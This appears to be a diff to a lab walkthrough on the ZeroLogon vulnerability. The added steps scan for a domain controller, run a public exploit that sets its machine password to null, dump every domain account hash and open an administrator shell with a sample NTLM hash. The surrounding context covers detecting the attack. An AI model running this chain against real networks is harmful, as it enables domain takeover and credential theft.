@@ -14,6 +14,17 @@ This attack is simple to leverage if you have a foothold in the same network as 
 * Create a virtual environment to put the attack script in: ` python3 -m virtualenv ZeroLogonEnv `
 * Enter the virtual environment: ` source ZeroLogonEnv/bin/activate `
 * Install the most recent version of the [impacket](https://github.com/SecureAuthCorp/impacket) module, at least 0.9.22: ` pip install git+https://github.com/SecureAuthCorp/Impacket `
+* Install evil-winrm, a powerful offensive shell that we will use to connect to the domain controller: ` gem install evil-winrm `
+
+## Launching the Exploit
+With the domain controller running we will launch everything from the kali box.
+* Start by scanning the network with nmap to find the domain controller, I saved mine to a file and utilized the address: ` nmap -sV -sC -oA scan/initial 192.168.194.128
+ `
+* Clone this script designed by Sq00ky from TryHackMe, this contains the actual exploit: `git clone https://github.com/Sq00ky/Zero-Logon-Exploit.git `
+💡 This is the point of no return, the script will create a null password which will expose the domain controller. The password will need to be replaced post exploit or the domain controller may not function properly.
+* Run the script using the hostname of the domain controller and it's IP address: ` python3 zeroLogon-NullPass.py AD01 192.168.194.128 ` 
+* Run this script from Impacket to view all of the accounts and hashes: ` secretsdump.py -just-dc -no-pass AD01\$@192.168.194.128 `
+* Launch a shell to the administrators account without a password using their hash: ` evil-wimrm -u Administrator -H cc1e04fc11a158d2196a7e9efa7a7069 -i 192.168.194.128 `
 
 ## Noticing Your System was Breached
 This is an extremely powerful exploit, if your domain controllers fell victim to ZeroLogon a malicious user could already have domain admin access. Fortunately, there is a way to view ZeroLogon in Windows Event Viewer.  
